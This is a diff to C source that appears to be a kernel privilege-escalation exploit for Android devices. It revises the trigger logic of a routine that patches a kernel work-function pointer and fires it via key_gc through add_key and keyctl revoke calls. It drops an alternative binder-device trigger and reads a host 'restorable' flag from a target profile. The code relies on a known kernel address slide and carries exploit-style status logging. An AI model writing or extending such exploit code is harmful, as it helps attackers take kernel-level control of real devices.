@@ -6119,37 +6119,9 @@ static int kdp_enforce_is_one(void)
     return n > 0 && b[0] == '1';
 }
 
-static int kdp_trigger(int host_kind)
+static int kdp_trigger(void)
 {
-    if (host_kind == 1)
-    {
-        int fd = open("/dev/binderfs/binder", O_RDWR | O_CLOEXEC);
-
-        if (fd < 0) fd = open("/dev/binder", O_RDWR | O_CLOEXEC);
-        if (fd < 0)
-        {
-            logf("[!] kdp: no binder device errno=%d\n", errno);
-            return 0;
-        }
-        logf("[+] kdp: binder trigger\n");
-        close(fd);
-        return 1;
-    }
-    if (host_kind == 2)
-    {
-        long key = syscall(SYS_add_key, "user", "ghostlock", "x", 1,
-                           -2 /* KEY_SPEC_PROCESS_KEYRING */);
-
-        if (key < 0)
-        {
-            logf("[!] kdp: add_key failed errno=%d\n", errno);
-            return 0;
-        }
-        logf("[+] kdp: key_gc trigger key=%ld\n", key);
-        (void)syscall(SYS_keyctl, 3 /* KEYCTL_REVOKE */, key, 0, 0, 0);
-        return 1;
-    }
-    return 0;
+    return umh_core_trigger_key_gc();
 }
 
 static int kdp_plant_once(unsigned long long target, int mode,
@@ -6188,7 +6160,12 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
     static const char s_env3[] = "ANDROID_DATA=/data";
     static const char s_env4[] = "ANDROID_ROOT=/system";
 
-    if (!profile->has_pipe || !profile->umh.present ||
+    if (!profile->umh.present)
+    {
+        logf("[-] kdp: profile has no usable key_gc host (key_gc missing or restorable=false)\n");
+        return 1;
+    }
+    if (!profile->has_pipe ||
         !profile->has_scratch || !profile->has_image_base ||
         !profile->has_phys_load || !g_slide_known)
     {
@@ -6374,7 +6351,7 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
     core.sub_cleanup = profile->umh.sub_cleanup;
     core.comp_task_list = profile->umh.comp_task_list;
     core.host.symbol = profile->umh.host_symbol;
-    core.host.restorable = 1;
+    core.host.restorable = profile->umh.host_restorable;
     for (int i = 0; i < 8; i++)
     {
         core.host.has[i] = profile->umh.host_has[i];
@@ -6400,11 +6377,10 @@ static int kdp_main(struct timer_profile *profile, unsigned char *raw)
             return 1;
         }
     }
-    logf("[+] kdp: host=%s patched (work.func=%#llx)\n",
-         profile->umh.host_kind == 1 ? "binder" : "key_gc",
+    logf("[+] kdp: host=key_gc patched (work.func=%#llx)\n",
          image_runtime + core.exec_work);
 
-    triggered = kdp_trigger(profile->umh.host_kind);
+    triggered = kdp_trigger();
     if (triggered)
     {
         for (int i = 0; i < 600; i++)
